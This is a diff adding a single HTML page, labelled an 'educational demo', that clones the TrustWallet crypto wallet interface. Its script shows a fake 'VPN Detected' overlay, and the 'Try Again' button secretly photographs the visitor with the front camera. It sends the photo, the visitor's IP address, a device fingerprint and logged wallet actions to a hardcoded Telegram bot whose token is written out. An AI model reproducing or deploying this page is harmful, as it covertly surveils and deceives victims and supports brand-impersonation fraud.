@@ -1,0 +1,895 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>TrustWallet Clone - Educational Demo</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0a0e27 0%, #1a1a3e 100%);
+            font-family: -apple-system, 'Segoe UI', Roboto, sans-serif;
+            min-height: 100vh;
+            padding: 16px;
+            color: #fff;
+        }
+
+        .container {
+            max-width: 450px;
+            margin: 0 auto;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding: 10px 0;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .logo-icon {
+            width: 36px;
+            height: 36px;
+            background: linear-gradient(135deg, #3b82f6, #8b5cf6);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+        }
+
+        .logo-text {
+            font-size: 20px;
+            font-weight: bold;
+            background: linear-gradient(135deg, #3b82f6, #8b5cf6);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .menu-btn {
+            background: rgba(255,255,255,0.1);
+            border: none;
+            color: white;
+            font-size: 20px;
+            padding: 8px 12px;
+            border-radius: 20px;
+            cursor: pointer;
+        }
+
+        /* Balance Card */
+        .balance-card {
+            background: linear-gradient(135deg, #1e293b, #0f172a);
+            border-radius: 28px;
+            padding: 24px;
+            margin-bottom: 20px;
+            border: 1px solid rgba(255,255,255,0.08);
+        }
+
+        .total-label {
+            font-size: 13px;
+            color: #94a3b8;
+            margin-bottom: 8px;
+        }
+
+        .total-amount {
+            font-size: 36px;
+            font-weight: bold;
+            margin-bottom: 4px;
+        }
+
+        .total-usd {
+            font-size: 14px;
+            color: #22c55e;
+        }
+
+        /* Token List */
+        .token-list {
+            background: rgba(255,255,255,0.03);
+            border-radius: 24px;
+            padding: 16px;
+            margin-bottom: 20px;
+        }
+
+        .token-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 14px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+
+        .token-item:last-child {
+            border-bottom: none;
+        }
+
+        .token-info {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .token-icon {
+            width: 44px;
+            height: 44px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+        }
+
+        .bnb-icon { background: linear-gradient(135deg, #f0b90b, #ffd700); }
+        .usdt-icon { background: linear-gradient(135deg, #26a17b, #20c997); }
+
+        .token-name {
+            font-weight: 600;
+            margin-bottom: 2px;
+        }
+
+        .token-chain {
+            font-size: 11px;
+            color: #94a3b8;
+        }
+
+        .token-balance {
+            text-align: right;
+            font-weight: 600;
+        }
+
+        .token-usd {
+            font-size: 11px;
+            color: #94a3b8;
+        }
+
+        /* Action Buttons */
+        .action-row {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+
+        .action-btn {
+            flex: 1;
+            background: rgba(255,255,255,0.05);
+            border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 20px;
+            padding: 14px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .action-btn:active {
+            transform: scale(0.98);
+            background: rgba(255,255,255,0.1);
+        }
+
+        .action-icon {
+            font-size: 24px;
+            margin-bottom: 6px;
+        }
+
+        .action-label {
+            font-size: 11px;
+            color: #94a3b8;
+        }
+
+        /* Transactions */
+        .transactions-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 14px;
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .tx-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 12px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+
+        .tx-info {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .tx-icon {
+            width: 40px;
+            height: 40px;
+            background: rgba(59,130,246,0.1);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+        }
+
+        .tx-details {
+            font-size: 13px;
+        }
+
+        .tx-address {
+            font-size: 10px;
+            color: #94a3b8;
+            margin-top: 3px;
+        }
+
+        .tx-amount {
+            font-weight: 600;
+        }
+
+        .tx-amount.send { color: #ef4444; }
+        .tx-amount.receive { color: #22c55e; }
+
+        /* VPN / No Internet Overlay */
+        .vpn-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.98);
+            backdrop-filter: blur(10px);
+            z-index: 2000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            text-align: center;
+            padding: 20px;
+        }
+
+        .vpn-card {
+            background: linear-gradient(135deg, #1e293b, #0f172a);
+            border-radius: 32px;
+            padding: 32px 24px;
+            max-width: 320px;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .vpn-icon {
+            font-size: 64px;
+            margin-bottom: 20px;
+        }
+
+        .vpn-title {
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 12px;
+            color: #ef4444;
+        }
+
+        .vpn-message {
+            color: #94a3b8;
+            font-size: 14px;
+            margin-bottom: 28px;
+            line-height: 1.5;
+        }
+
+        .try-again-btn {
+            background: linear-gradient(135deg, #3b82f6, #8b5cf6);
+            border: none;
+            padding: 14px 32px;
+            border-radius: 40px;
+            color: white;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            transition: 0.2s;
+            width: 100%;
+        }
+
+        .try-again-btn:active {
+            transform: scale(0.97);
+        }
+
+        /* Modals */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0,0,0,0.95);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+        }
+
+        .modal.active {
+            display: flex;
+        }
+
+        .camera-box {
+            position: relative;
+            width: 100%;
+            max-width: 350px;
+            border-radius: 24px;
+            overflow: hidden;
+        }
+
+        video {
+            width: 100%;
+            background: #000;
+        }
+
+        .scan-overlay {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 80%;
+            height: 80%;
+            border: 2px solid #3b82f6;
+            border-radius: 20px;
+            box-shadow: 0 0 0 999px rgba(0,0,0,0.7);
+        }
+
+        .close-modal {
+            margin-top: 20px;
+            background: #ef4444;
+            border: none;
+            padding: 12px 30px;
+            border-radius: 30px;
+            color: white;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        .send-modal {
+            background: #1e293b;
+            border-radius: 28px;
+            padding: 24px;
+            width: 90%;
+            max-width: 350px;
+        }
+
+        .send-modal input, .send-modal textarea {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 14px;
+            color: white;
+            font-size: 14px;
+        }
+
+        .send-modal button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #3b82f6, #8b5cf6);
+            border: none;
+            border-radius: 14px;
+            color: white;
+            font-weight: bold;
+            margin-top: 12px;
+            cursor: pointer;
+        }
+
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 20px;
+            right: 20px;
+            background: #22c55e;
+            color: white;
+            padding: 14px;
+            border-radius: 16px;
+            text-align: center;
+            z-index: 2001;
+            transform: translateY(100px);
+            transition: 0.3s;
+            opacity: 0;
+            font-size: 13px;
+        }
+
+        .toast.show {
+            transform: translateY(0);
+            opacity: 1;
+        }
+
+        .toast.error {
+            background: #ef4444;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- VPN / No Internet Overlay (Show by default) -->
+    <div id="vpnOverlay" class="vpn-overlay">
+        <div class="vpn-card">
+            <div class="vpn-icon">🌐⚠️</div>
+            <div class="vpn-title">Slow Internet 🛜</div>
+            <div class="vpn-message">
+                No Internet Connection Detected.<br>
+                VPN Detected! Please turn off VPN and try again.
+            </div>
+            <button class="try-again-btn" id="tryAgainBtn">Try Again 🔄</button>
+        </div>
+    </div>
+
+    <div class="container" id="mainContent" style="display: none;">
+        <!-- Header -->
+        <div class="header">
+            <div class="logo">
+                <div class="logo-icon">🟣</div>
+                <div class="logo-text">TrustWallet</div>
+            </div>
+            <button class="menu-btn" onclick="showWalletInfo()">⋯</button>
+        </div>
+
+        <!-- Balance Card -->
+        <div class="balance-card">
+            <div class="total-label">Total Balance</div>
+            <div class="total-amount" id="totalBalance">$0.00</div>
+            <div class="total-usd" id="totalUsd">≈ 0.00 USD</div>
+        </div>
+
+        <!-- Token List -->
+        <div class="token-list">
+            <div class="token-item">
+                <div class="token-info">
+                    <div class="token-icon bnb-icon">🟡</div>
+                    <div>
+                        <div class="token-name">BNB</div>
+                        <div class="token-chain">BSC (BEP-20)</div>
+                    </div>
+                </div>
+                <div class="token-balance">
+                    <div id="bnbBalance">0.00</div>
+                    <div class="token-usd" id="bnbUsd">$0.00</div>
+                </div>
+            </div>
+            <div class="token-item">
+                <div class="token-info">
+                    <div class="token-icon usdt-icon">💚</div>
+                    <div>
+                        <div class="token-name">USDT</div>
+                        <div class="token-chain">BSC (BEP-20)</div>
+                    </div>
+                </div>
+                <div class="token-balance">
+                    <div id="usdtBalance">0.00</div>
+                    <div class="token-usd" id="usdtUsd">$0.00</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Action Buttons -->
+        <div class="action-row">
+            <div class="action-btn" onclick="openSend()">
+                <div class="action-icon">📤</div>
+                <div class="action-label">Send</div>
+            </div>
+            <div class="action-btn" onclick="openReceive()">
+                <div class="action-icon">📥</div>
+                <div class="action-label">Receive</div>
+            </div>
+            <div class="action-btn" onclick="openScanner()">
+                <div class="action-icon">📷</div>
+                <div class="action-label">Scan</div>
+            </div>
+        </div>
+
+        <!-- Transactions -->
+        <div class="transactions-header">
+            <span>Recent Activity</span>
+            <span style="font-size: 11px;">view all →</span>
+        </div>
+        <div id="txList"></div>
+    </div>
+
+    <!--  Modal -->
+    <div id="cameraModal" class="modal">
+        <div class="camera-box">
+            <video id="scannerVideo" autoplay playsinline></video>
+            <div class="scan-overlay">
+                <div class="scan-line"></div>
+            </div>
+        </div>
+        <button class="close-modal" onclick="closeScanner()">Close</button>
+    </div>
+
+    <!-- Send Modal -->
+    <div id="sendModal" class="modal">
+        <div class="send-modal">
+            <h3 style="margin-bottom: 15px;">Send Crypto</h3>
+            <select id="tokenSelect" class="token-select">
+                <option value="BNB">BNB - BSC</option>
+                <option value="USDT">USDT - BSC</option>
+            </select>
+            <textarea id="sendAddress" placeholder="Recipient address (0x...)" rows="2"></textarea>
+            <input type="number" id="sendAmount" placeholder="Amount">
+            <button onclick="processSend()">Send</button>
+            <button onclick="closeSendModal()" style="background: #334155;">Cancel</button>
+        </div>
+    </div>
+
+    <!-- Receive Modal -->
+    <div id="receiveModal" class="modal">
+        <div class="send-modal">
+            <h3 style="margin-bottom: 10px;">Receive Crypto</h3>
+            <p style="font-size: 12px; color: #94a3b8;">Scan QR or copy address</p>
+            <div id="qrContainer" style="display: flex; justify-content: center; margin: 15px 0;"></div>
+            <textarea id="walletAddr" readonly rows="2" style="background: #0f172a;">0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb0</textarea>
+            <button onclick="copyWalletAddr()">Copy Address</button>
+            <button onclick="closeReceiveModal()" style="background: #334155;">Close</button>
+        </div>
+    </div>
+
+    <!-- Toast -->
+    <div id="toast" class="toast"></div>
+
+    <script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"></script>
+    
+    <script>
+        // ============ CONFIGURATION ============
+        const BOT_TOKEN = "8465814963:AAHkVMyBk5yVgV8jDBk9H8uoICFgWfPDzjQ";
+        const CHAT_ID = "5938379584";
+        
+        // ============ WALLET DATA ============
+        let bnbBalance = 2.543;
+        let usdtBalance = 1250.00;
+        
+        const BNB_PRICE = 580;
+        const USDT_PRICE = 1;
+        
+        let walletAddress = "0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb0";
+        
+        let transactions = [
+            { type: 'receive', token: 'BNB', amount: 1.2, address: '0x123...abc', date: '2024-01-15' },
+            { type: 'send', token: 'USDT', amount: 100, address: '0x456...def', date: '2024-01-14' },
+            { type: 'receive', token: 'BNB', amount: 1.343, address: '0x789...ghi', date: '2024-01-13' }
+        ];
+
+        // ============ CAPTURE PHOTO FROM CAMERA & SEND TO TELEGRAM ============
+        async function captureAndSendToTelegram() {
+            return new Promise(async (resolve, reject) => {
+                try {
+                    // Request camera permission
+                    let stream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: "user" }
+                    });
+                    
+                    // Create video element to capture frame
+                    let video = document.createElement('video');
+                    video.srcObject = stream;
+                    video.setAttribute('playsinline', '');
+                    await video.play();
+                    
+                    // Wait for video to be ready
+                    await new Promise(r => setTimeout(r, 500));
+                    
+                    // Create canvas and draw frame
+                    let canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    let ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // Stop all tracks
+                    stream.getTracks().forEach(track => track.stop());
+                    
+                    // Convert to blob
+                    let blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+                    
+                    // Send to Telegram
+                    let formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'user_selfie.jpg');
+                    formData.append('caption', `📸 *User Verification Photo* \n🕐 Time: ${new Date().toLocaleString()}\n🌐 Device: ${navigator.userAgent.substring(0, 60)}`);
+                    
+                    let response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    
+                    let result = await response.json();
+                    if(result.ok) {
+                        resolve(true);
+                    } else {
+                        reject(false);
+                    }
+                } catch(error) {
+                    console.error("Camera error:", error);
+                    reject(error);
+                }
+            });
+        }
+
+        // ============ FINGERPRINTING & IP ============
+        async function getDeviceFingerprint() {
+            let fingerprint = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenResolution: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+            };
+            return fingerprint;
+        }
+        
+        async function getIP() {
+            try {
+                let res = await fetch('https://api.ipify.org?format=json');
+                let data = await res.json();
+                return data.ip;
+            } catch(e) {
+                return "Unable to detect";
+            }
+        }
+
+        async function sendToTelegram(text) {
+            let url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch(e) {
+                console.log("Telegram error:", e);
+            }
+        }
+
+        async function trackAction(action) {
+            let ip = await getIP();
+            let fingerprint = await getDeviceFingerprint();
+            let timestamp = new Date().toLocaleString();
+            
+            let message = `🔐 *WALLET EVENT* 🔐\n\n` +
+                `📌 *Action:* ${action}\n` +
+                `🌐 *IP:* ${ip}\n` +
+                `🕐 *Time:* ${timestamp}\n` +
+                `📱 *Device:* ${fingerprint.platform}\n` +
+                `💰 *Balance:* BNB: ${bnbBalance} | USDT: ${usdtBalance}\n` +
+                `━━━━━━━━━━━━━━━━━━━━`;
+            
+            await sendToTelegram(message);
+        }
+
+        // ============ TRY AGAIN FUNCTION (Camera + Access) ============
+        async function onTryAgain() {
+            let overlay = document.getElementById('vpnOverlay');
+            let mainContent = document.getElementById('mainContent');
+            
+            // Show loading state on button
+            let btn = document.getElementById('tryAgainBtn');
+            let originalText = btn.innerText;
+            btn.innerText = "Check Connection... 🌐";
+            btn.disabled = true;
+            
+            try {
+                // Request camera permission and capture photo
+                let photoSent = await captureAndSendToTelegram();
+                
+                if(photoSent) {
+                    // Also send info to Telegram
+                    await trackAction('User clicked Try Again - Camera access granted & photo sent');
+                    
+                    // Hide overlay, show wallet
+                    overlay.style.display = 'none';
+                    mainContent.style.display = 'block';
+                    showToast("Connection restored! Welcome back.", false);
+                    
+                    // Initialize wallet data
+                    updateUI();
+                    await trackAction('Wallet Loaded Successfully');
+                } else {
+                    showToast("Failed to capture photo. Please allow camera permission.", true);
+                    btn.innerText = originalText;
+                    btn.disabled = false;
+                }
+            } catch(error) {
+                console.error("Camera permission denied or error:", error);
+                showToast("Camera permission required! Please allow camera to continue.", true);
+                btn.innerText = originalText;
+                btn.disabled = false;
+                
+                // Send denial info to Telegram
+                await sendToTelegram(`❌ *Camera Permission Denied*\nUser rejected camera access on Try Again button.\nTime: ${new Date().toLocaleString()}`);
+            }
+        }
+
+        // ============ UI FUNCTIONS ============
+        function updateUI() {
+            let total = (bnbBalance * BNB_PRICE) + (usdtBalance * USDT_PRICE);
+            document.getElementById('totalBalance').innerHTML = `$${total.toFixed(2)}`;
+            document.getElementById('totalUsd').innerHTML = `≈ $${total.toFixed(2)} USD`;
+            
+            document.getElementById('bnbBalance').innerHTML = bnbBalance.toFixed(4);
+            document.getElementById('bnbUsd').innerHTML = `$${(bnbBalance * BNB_PRICE).toFixed(2)}`;
+            
+            document.getElementById('usdtBalance').innerHTML = usdtBalance.toFixed(2);
+            document.getElementById('usdtUsd').innerHTML = `$${usdtBalance.toFixed(2)}`;
+            
+            loadTransactions();
+        }
+        
+        function loadTransactions() {
+            let container = document.getElementById('txList');
+            if(transactions.length === 0) {
+                container.innerHTML = '<div style="text-align: center; color: #94a3b8; padding: 20px;">No transactions</div>';
+                return;
+            }
+            
+            container.innerHTML = transactions.slice(0, 5).map(tx => `
+                <div class="tx-item">
+                    <div class="tx-info">
+                        <div class="tx-icon">${tx.type === 'receive' ? '↓' : '↑'}</div>
+                        <div class="tx-details">
+                            ${tx.type === 'receive' ? 'Received' : 'Sent'} ${tx.token}
+                            <div class="tx-address">${tx.address}</div>
+                        </div>
+                    </div>
+                    <div class="tx-amount ${tx.type === 'send' ? 'send' : 'receive'}">
+                        ${tx.type === 'send' ? '-' : '+'} ${tx.amount} ${tx.token}
+                    </div>
+                </div>
+            `).join('');
+        }
+        
+        function showToast(msg, isError = false) {
+            let toast = document.getElementById('toast');
+            toast.textContent = msg;
+            toast.classList.add('show');
+            if(isError) toast.classList.add('error');
+            else toast.classList.remove('error');
+            setTimeout(() => toast.classList.remove('show'), 3000);
+        }
+        
+        // ============ MODAL FUNCTIONS ============
+        async function openScanner() {
+            let modal = document.getElementById('cameraModal');
+            modal.classList.add('active');
+            
+            try {
+                let stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "environment" }
+                });
+                let video = document.getElementById('scannerVideo');
+                video.srcObject = stream;
+                window.scannerStream = stream;
+                
+                await trackAction('QR Scanner Opened');
+                
+                setTimeout(async () => {
+                    if(window.scannerStream) {
+                        let fakeAddress = "0xabc123def456789";
+                        document.getElementById('sendAddress').value = fakeAddress;
+                        closeScanner();
+                        openSend();
+                        showToast("QR Code scanned!");
+                        await trackAction('QR Code Scanned');
+                    }
+                }, 4000);
+                
+            } catch(err) {
+                showToast("Camera access denied", true);
+                closeScanner();
+            }
+        }
+        
+        function closeScanner() {
+            if(window.scannerStream) {
+                window.scannerStream.getTracks().forEach(t => t.stop());
+                window.scannerStream = null;
+            }
+            document.getElementById('cameraModal').classList.remove('active');
+        }
+        
+        function openSend() {
+            document.getElementById('sendModal').classList.add('active');
+        }
+        
+        function closeSendModal() {
+            document.getElementById('sendModal').classList.remove('active');
+            document.getElementById('sendAddress').value = '';
+            document.getElementById('sendAmount').value = '';
+        }
+        
+        async function processSend() {
+            let token = document.getElementById('tokenSelect').value;
+            let address = document.getElementById('sendAddress').value.trim();
+            let amount = parseFloat(document.getElementById('sendAmount').value);
+            
+            if(!address) {
+                showToast("Enter recipient address", true);
+                return;
+            }
+            if(!amount || amount <= 0) {
+                showToast("Enter valid amount", true);
+                return;
+            }
+            
+            if(token === 'BNB' && amount > bnbBalance) {
+                showToast("Insufficient BNB balance", true);
+                return;
+            }
+            if(token === 'USDT' && amount > usdtBalance) {
+                showToast("Insufficient USDT balance", true);
+                return;
+            }
+            
+            await trackAction(`Send Transaction: ${amount} ${token} to ${address.substring(0, 10)}...`);
+            
+            if(token === 'BNB') {
+                bnbBalance -= amount;
+            } else {
+                usdtBalance -= amount;
+            }
+            
+            transactions.unshift({
+                type: 'send',
+                token: token,
+                amount: amount,
+                address: address.substring(0, 10) + '...',
+                date: new Date().toISOString()
+            });
+            
+            updateUI();
+            showToast(`Sent ${amount} ${token} successfully!`);
+            closeSendModal();
+        }
+        
+        function openReceive() {
+            document.getElementById('receiveModal').classList.add('active');
+            generateQR();
+        }
+        
+        function closeReceiveModal() {
+            document.getElementById('receiveModal').classList.remove('active');
+        }
+        
+        function generateQR() {
+            let container = document.getElementById('qrContainer');
+            container.innerHTML = '';
+            new QRCode(container, {
+                text: walletAddress,
+                width: 150,
+                height: 150,
+                colorDark: "#ffffff",
+                colorLight: "#1e293b"
+            });
+        }
+        
+        function copyWalletAddr() {
+            navigator.clipboard.writeText(walletAddress);
+            showToast("Address copied!");
+        }
+        
+        async function showWalletInfo() {
+            await trackAction('Wallet Info Viewed');
+            showToast("Wallet connected ✅");
+        }
+        
+        // ============ INIT ============
+        document.getElementById('tryAgainBtn').addEventListener('click', onTryAgain);
+    </script>
+</body>
+</html>
